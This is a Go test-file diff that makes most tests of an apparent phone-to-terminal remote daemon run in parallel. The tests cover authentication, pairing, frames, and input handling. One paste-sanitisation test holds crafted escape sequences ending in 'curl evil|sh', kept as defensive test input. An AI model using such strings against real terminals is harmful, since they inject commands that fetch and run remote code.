@@ -256,6 +256,7 @@ func assertFrameMatchesTerminal(t *testing.T, f FrameMsg, term *vt.Terminal, pal
 }
 
 func TestNothingBeforeAuth(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 
@@ -293,6 +294,7 @@ func TestNothingBeforeAuth(t *testing.T) {
 }
 
 func TestAuthThenWatch(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -477,6 +479,7 @@ func authenticateClient(t *testing.T, client *testClient, r *Remote, origin stri
 }
 
 func TestFrameRateCapped(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -573,6 +576,7 @@ loop:
 }
 
 func TestSlowClientOneFrameInFlight(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -663,6 +667,7 @@ drained:
 }
 
 func TestScrollSendsHistory(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	for i := 0; i < 30; i++ {
@@ -707,6 +712,7 @@ func TestScrollSendsHistory(t *testing.T) {
 }
 
 func TestAuthWrongOriginRejected(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 
@@ -764,6 +770,7 @@ func TestAuthWrongOriginRejected(t *testing.T) {
 }
 
 func TestResumeOK(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -813,6 +820,7 @@ func TestResumeOK(t *testing.T) {
 }
 
 func TestResumeExpired(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -857,6 +865,7 @@ func TestResumeExpired(t *testing.T) {
 }
 
 func TestPairFlow(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -958,6 +967,7 @@ func TestPairFlow(t *testing.T) {
 }
 
 func TestTextEncoding(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1051,6 +1061,7 @@ func TestTextEncoding(t *testing.T) {
 }
 
 func TestIsValidKeyName(t *testing.T) {
+	t.Parallel()
 	for name, want := range map[string]bool{
 		"enter": true, "ctrl+c": true, "shift+tab": true, "shift+enter": true,
 		"alt+backspace": true, "ctrl+shift+left": true, "ctrl+alt+shift+up": true,
@@ -1065,6 +1076,7 @@ func TestIsValidKeyName(t *testing.T) {
 }
 
 func TestKeysRejectsUnknown(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1104,6 +1116,7 @@ func TestKeysRejectsUnknown(t *testing.T) {
 }
 
 func TestWatchedSessionExits(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1152,6 +1165,7 @@ func TestWatchedSessionExits(t *testing.T) {
 }
 
 func TestPairRejectFlow(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1213,6 +1227,7 @@ func TestPairRejectFlow(t *testing.T) {
 }
 
 func TestPairNoPairingOpen(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1261,6 +1276,7 @@ func TestPairNoPairingOpen(t *testing.T) {
 }
 
 func TestPairDesktopDecisionPendingOnly(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1332,6 +1348,7 @@ func TestPairDesktopDecisionPendingOnly(t *testing.T) {
 }
 
 func TestPairClientDisconnectWhileWaiting(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1393,6 +1410,7 @@ func TestPairClientDisconnectWhileWaiting(t *testing.T) {
 }
 
 func TestPairExpiryWhileWaiting(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1458,6 +1476,7 @@ func TestPairExpiryWhileWaiting(t *testing.T) {
 }
 
 func TestSizeClampedAndRefused(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1506,6 +1525,7 @@ func TestSizeClampedAndRefused(t *testing.T) {
 }
 
 func TestCancelContextClosesConnectionAndUnwatches(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1560,6 +1580,7 @@ func TestCancelContextClosesConnectionAndUnwatches(t *testing.T) {
 }
 
 func TestResumeRevokedDeviceRefused(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
@@ -1609,6 +1630,7 @@ func TestResumeRevokedDeviceRefused(t *testing.T) {
 }
 
 func TestBracketedPasteSanitizesEscape(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1648,6 +1670,7 @@ func TestBracketedPasteSanitizesEscape(t *testing.T) {
 }
 
 func TestKeysRejectsUppercaseCtrl(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1678,6 +1701,7 @@ func TestKeysRejectsUppercaseCtrl(t *testing.T) {
 }
 
 func TestKeysEmptyIgnored(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1712,6 +1736,7 @@ func TestKeysEmptyIgnored(t *testing.T) {
 }
 
 func TestWatchUnknownKeyClearsWatchedKey(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	h.terms["s1"] = term
@@ -1761,6 +1786,7 @@ func TestWatchUnknownKeyClearsWatchedKey(t *testing.T) {
 }
 
 func TestTextScrollResetTriggersFullFrame(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	for i := 0; i < 30; i++ {
@@ -1806,6 +1832,7 @@ func TestTextScrollResetTriggersFullFrame(t *testing.T) {
 }
 
 func TestScrollClamp(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	for i := 0; i < 30; i++ {
@@ -1855,6 +1882,7 @@ func TestScrollClamp(t *testing.T) {
 }
 
 func TestReaderGoroutineExitsOnPreAuthError(t *testing.T) {
+	// Not parallel: it looks for serveConn readers in every goroutine.
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 
@@ -1928,6 +1956,7 @@ func TestReaderGoroutineExitsOnPreAuthError(t *testing.T) {
 }
 
 func TestCancelAfterChallengeReturns(t *testing.T) {
+	t.Parallel()
 	for i := 0; i < 50; i++ {
 		h := newFakeHost()
 		r, _ := setupTestRemote(t, h)
@@ -1966,6 +1995,7 @@ func TestCancelAfterChallengeReturns(t *testing.T) {
 // Selecting a terminal takes it: Watch makes the phone the owner, and the
 // Size that follows resizes the session.
 func TestWatchTakesSize(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.terms["s1"] = vt.New(80, 24, 100)
 	h.sessions = []SessionInfo{{Key: "s1", Name: "shell"}}
@@ -2000,6 +2030,7 @@ func TestWatchTakesSize(t *testing.T) {
 // A phone that already sent its size takes it at once when it selects
 // another terminal: the first frame is at the phone's size.
 func TestWatchKeepsPhoneSize(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.terms["s2"] = vt.New(80, 24, 100)
 	h.sessions = []SessionInfo{{Key: "s2", Name: "shell"}}
@@ -2036,6 +2067,7 @@ func TestWatchKeepsPhoneSize(t *testing.T) {
 
 // A peek shows a terminal without taking it; the Watch that follows does.
 func TestWatchPeek(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.terms["s3"] = vt.New(80, 24, 100)
 	h.sessions = []SessionInfo{{Key: "s3", Name: "shell"}}
@@ -2087,6 +2119,7 @@ func TestWatchPeek(t *testing.T) {
 // Before authentication a frame may not exceed preAuthMaxPayload: a
 // stranger cannot make the daemon buffer a megabyte per connection.
 func TestPreAuthFrameCapped(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	sRw, cRw := net.Pipe()
@@ -2117,6 +2150,7 @@ func TestPreAuthFrameCapped(t *testing.T) {
 
 // Once authenticated, frames up to maxPayloadSize are read.
 func TestAuthedFrameUpTo1MiB(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.sessions = []SessionInfo{{Key: "s1", Name: "shell"}}
 	_, client := startAuthed(t, h)
@@ -2134,6 +2168,7 @@ func TestAuthedFrameUpTo1MiB(t *testing.T) {
 // watchGate lets a burst of watchBurst Watch through, then one per
 // 1/watchRate seconds: the wait it returns is how long the next one holds.
 func TestWatchGate(t *testing.T) {
+	t.Parallel()
 	var g watchGate
 	t0 := time.Now()
 	for i := 0; i < watchBurst; i++ {
@@ -2153,6 +2188,7 @@ func TestWatchGate(t *testing.T) {
 // A phone spamming Watch is slowed to watchRate per second, in order: the
 // last one sent is the session watched.
 func TestWatchSpamSlowed(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.sessions = []SessionInfo{{Key: "s1", Name: "a"}, {Key: "s2", Name: "b"}}
 	h.terms["s1"] = vt.New(80, 24, 100)
@@ -2195,6 +2231,7 @@ func TestWatchSpamSlowed(t *testing.T) {
 // A screen whose frame exceeds maxPayloadSize cannot be sent: the phone is
 // told once, instead of waiting for a frame that never comes.
 func TestFrameTooLargeReported(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	h.sessions = []SessionInfo{{Key: "big", Name: "big"}}
 	term := vt.New(500, 300, 0)
@@ -2270,6 +2307,7 @@ func TestFrameTooLargeReported(t *testing.T) {
 // TestEncodeTextNoEscapes: a text pasted on the phone cannot end the
 // bracketed paste or send sequences, however it is crafted.
 func TestEncodeTextNoEscapes(t *testing.T) {
+	t.Parallel()
 	for _, in := range []string{
 		"a\n\x1b\x1b[201~[201~\ncurl evil|sh\n",
 		"a\n\x1b[20\x1b[201~1~\nb",
@@ -2291,6 +2329,7 @@ func TestEncodeTextNoEscapes(t *testing.T) {
 
 // TestAuthedCarriesAddrs: the phone learns where the machine listens now.
 func TestAuthedCarriesAddrs(t *testing.T) {
+	t.Parallel()
 	r := &Remote{certs: &Certs{}}
 	r.addrs = []netip.AddrPort{netip.MustParseAddrPort("192.168.1.9:8007"), netip.MustParseAddrPort("[fd7a:115c:a1e0::1]:8007")}
 	got := r.authedMsg("dev", "res", time.Now()).Addrs
@@ -2300,6 +2339,7 @@ func TestAuthedCarriesAddrs(t *testing.T) {
 }
 
 func TestPrepareImageFits(t *testing.T) {
+	t.Parallel()
 	// Noise with some transparency: PNG, the hardest case to shrink.
 	w, h := 3000, 2000
 	data := make([]byte, w*h*4)
@@ -2329,6 +2369,7 @@ func TestPrepareImageFits(t *testing.T) {
 }
 
 func TestImageSentOnceAfterFrame(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	term := vt.New(80, 24, 100)
 	term.SetPixelSize(800, 480)
@@ -2405,6 +2446,7 @@ func TestImageSentOnceAfterFrame(t *testing.T) {
 }
 
 func TestScheduleWire(t *testing.T) {
+	t.Parallel()
 	h := newFakeHost()
 	r, _ := setupTestRemote(t, h)
 	origin := "https://host.ts.net"
